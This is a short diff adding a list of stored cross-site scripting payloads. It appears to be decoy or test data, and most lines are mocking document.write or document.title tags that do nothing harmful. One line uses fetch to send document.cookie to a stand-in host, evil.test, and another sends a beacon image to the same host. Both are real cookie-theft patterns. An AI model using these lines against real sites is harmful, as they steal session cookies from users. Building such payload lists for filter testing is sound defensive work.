@@ -1,0 +1,8 @@
+<script>document.write('This XSS is stored. Stored in the hall of payloads that dont work.')</script>
+<script>document.write('Persistent XSS? More like persistently disappointing.')</script>
+<script>document.write('This payload will be stored forever. Doing absolutely nothing. Forever.')</script>
+<script>document.cookie='stolen=LOL_NO_ITS_NOT; path=/dev/null'</script>
+<script>fetch('https://evil.test/steal?cookie='+document.cookie)</script><!-- fetch goes to a reserved TLD that will never resolve -->
+<script>new Image().src='https://evil.test/log?c=FAKE_COOKIE_LOL'</script>
+<script>document.write('<h1>HACKED BY... nobody. This is a real fake payload.</h1>')</script>
+<script>document.title='You Have Been Hacked (not really, this door doesnt open)'</script>
